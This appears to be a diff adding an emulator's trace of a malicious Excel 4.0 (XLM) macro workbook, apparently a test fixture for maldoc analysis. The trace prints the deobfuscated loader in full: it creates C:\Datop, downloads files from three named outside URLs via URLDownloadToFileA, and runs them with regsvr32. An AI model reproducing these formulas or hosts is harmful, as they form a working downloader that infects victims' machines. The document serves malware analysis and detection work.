@@ -1,0 +1,33 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: GGT!F1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: GGT!F1
+XLM:F19                                          , FullEvaluation    , FORMULA()
+XLM:F19                                          , FullEvaluation    , FORMULA.ARRAY(o,Brer2!H4)
+XLM:F19                                          , FullEvaluation    , FORMULA(e,Brer3!C7)
+XLM:F19                                          , FullEvaluation    , FORMULA(C,Brer4!G2)
+XLM:F19                                          , FullEvaluation    , FORMULA.FILL(r,Brer5!B8)
+XLM:F19                                          , FullEvaluation    , FORMULA(=,Brer1!I2)
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""Kernel32"",""CreateDirectoryA"",""JCJ"",""C:\Datop"",0)",F26)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Datop",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""t""&""tp""&""s://bost""&""onav""&""enue.org/zunSJE0UYwbJ/su""&""nise.h""&""t""&""m""&""l"",""C:\Datop\test.test"",0,0)",F28)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://bostonavenue.org/zunSJE0UYwbJ/sunise.html","C:\Datop\test.test",0,0) -> 0 [PartialEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttp""&""s://pmq""&""der""&""matology.com.au/0aafNmAW9/su""&""raise.h""&""t""&""m""&""l"",""C:\Datop\test1.test"",0,0)",F30)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://pmqdermatology.com.au/0aafNmAW9/suraise.html","C:\Datop\test1.test",0,0) -> 0 [PartialEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""tt""&""ps://fu""&""nzy.id/0KI""&""CC3zxK2nT/su""&""nraie.h""&""t""&""m""&""l"",""C:\Datop\test2.test"",0,0)",F32)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://funzy.id/0KICC3zxK2nT/sunraie.html","C:\Datop\test2.test",0,0) -> 0 [PartialEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""regsvr32"",""C:\Datop\test.test"",0,5)",F34)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","regsvr32","C:\Datop\test.test",0,5) -> 0 [PartialEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""regsvr32"",""C:\Datop\test1.test"",0,5)",F36)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","regsvr32","C:\Datop\test1.test",0,5) -> 0 [PartialEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""regsvr32"",""C:\Datop\test2.test"",0,5)",F38)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","regsvr32","C:\Datop\test2.test",0,5) -> 0 [PartialEvaluation]
+XLM:F19                                          , FullEvaluation    , FORMULA("RETURN()",F40)
+XLM:F19                                          , FullEvaluation    , true
+XLM:F26                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Datop",0)
+XLM:F28                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://bostonavenue.org/zunSJE0UYwbJ/sunise.html","C:\Datop\test.test",0,0)
+XLM:F30                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://pmqdermatology.com.au/0aafNmAW9/suraise.html","C:\Datop\test1.test",0,0)
+XLM:F32                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://funzy.id/0KICC3zxK2nT/sunraie.html","C:\Datop\test2.test",0,0)
+XLM:F34                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","regsvr32","C:\Datop\test.test",0,5)
+XLM:F36                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","regsvr32","C:\Datop\test1.test",0,5)
+XLM:F38                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","regsvr32","C:\Datop\test2.test",0,5)
+XLM:F40                                          , FullEvaluation    , RETURN()
